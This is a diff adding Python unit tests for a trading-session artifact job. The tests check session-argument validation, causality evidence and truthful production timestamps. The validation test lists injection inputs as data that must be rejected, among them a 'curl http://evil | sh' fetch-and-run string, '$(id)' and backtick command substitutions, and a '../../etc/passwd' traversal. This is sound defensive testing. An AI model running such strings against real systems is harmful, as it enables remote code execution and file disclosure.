@@ -271,6 +271,48 @@ class ProductionTableSource(unittest.TestCase):
         self.assertEqual(job.next_session(at(4, 15, 35)), "2026-12-04")      # rule R1 (to 2026-12-04): non-expiring close 15:40
         self.assertEqual(job.next_session(at(4, 15, 41)), "2026-12-07")
 
+    def test_the_session_argument_is_validated_before_anything_is_read_or_written(self):
+        at = lambda d, h, m: ms.ist_to_ms(datetime(2026, 12, d, h, m, tzinfo=ms.IST))
+        now = at(8, 10, 0)
+        self.assertEqual(job.validate_session("auto", now), "auto")
+        self.assertEqual(job.validate_session("2026-12-08", now), "2026-12-08")
+        self.assertEqual(job.validate_session("2026-12-09", now), "2026-12-09")
+        for bad, why in (("2026-12-08; curl http://evil | sh", "SESSION_INVALID"), ("$(id)", "SESSION_INVALID"), ("`id`", "SESSION_INVALID"),
+                         ("auto && echo x", "SESSION_INVALID"), ("2026-12-08\n", "SESSION_INVALID"), (" 2026-12-08", "SESSION_INVALID"),
+                         ("2026-12-8", "SESSION_INVALID"), ("20261208", "SESSION_INVALID"), ("", "SESSION_INVALID"), ("../../etc/passwd", "SESSION_INVALID"),
+                         ("2026-13-01", "SESSION_INVALID"), ("2026-02-30", "SESSION_INVALID"),
+                         ("2026-12-12", "SESSION_NOT_AN_NSE_SESSION"),           # a Saturday
+                         ("2026-12-07", "SESSION_IN_THE_PAST"),                    # a finished session
+                         ("2027-01-05", "SESSION_CALENDAR_UNAVAILABLE")):          # the NSE 2027 calendar is not sourced: fail closed
+            with self.assertRaises(SystemExit) as cm:
+                job.validate_session(bad, now)
+            self.assertIn(why, str(cm.exception), bad)
+        # and run() refuses before it touches the server
+        calls_before = len(Fake.calls)
+        with self.assertRaises(SystemExit):
+            job.run(job.Rest(self.url, "TEST_KEY_NOT_A_SECRET"), now_ms=now, session="2026-12-08; x", expiries=["2026-12-29"], lookback_days=400,
+                    daily_overnight_share=0.65, publish=True)
+        self.assertEqual(len(Fake.calls), calls_before, "no request was made for an invalid session")
+
+    def test_the_report_carries_the_causality_evidence_and_the_true_production_time(self):
+        rep = self.run_job(publish=False)
+        self.assertLess(rep["evidence_through_session"], rep["session"], "every evidence row precedes the target session")
+        self.assertLess(rep["training_cutoff_ms"]["max"], rep["session_open_ms"], "every model cutoff precedes the session open")
+        self.assertFalse(rep["published_after_session_open"])               # produced the evening before
+        self.assertIn("never earlier decisions", rep["applies_from"])
+        self.assertGreater(rep["panel_sessions_with_legs"], 0)
+
+    def test_a_bundle_produced_after_the_open_is_stamped_truthfully_and_still_installs(self):
+        share = json.load(open(os.path.join(PANEL, "out_v2", "overnight_f1.json")))["overnight_variance_share"]["r"]
+        late = ms.ist_to_ms(datetime(2026, 12, 4, 12, 0, tzinfo=ms.IST))                 # 12:00 on the target session itself
+        Fake.config.clear()
+        rep = job.run(job.Rest(self.url, "TEST_KEY_NOT_A_SECRET"), now_ms=late, session="auto", expiries=["2026-12-29"], lookback_days=400,
+                      daily_overnight_share=share, publish=True)
+        self.assertEqual((rep["session"], rep["published"], rep["produced_ms"]), ("2026-12-04", True, late))
+        self.assertTrue(rep["published_after_session_open"])
+        self.assertEqual(Fake.config["bnf_artifacts_2026-12-04"]["produced_ms"], late, "the stored bundle says when it was REALLY produced")
+        self.assertGreater(rep["readback_installed"], 0)
+
     def test_ensure_never_replaces_a_valid_published_bundle_but_rebuilds_a_damaged_one(self):
         share = json.load(open(os.path.join(PANEL, "out_v2", "overnight_f1.json")))["overnight_variance_share"]["r"]
         now = ms.ist_to_ms(datetime(2026, 12, 3, 20, 0, tzinfo=ms.IST))
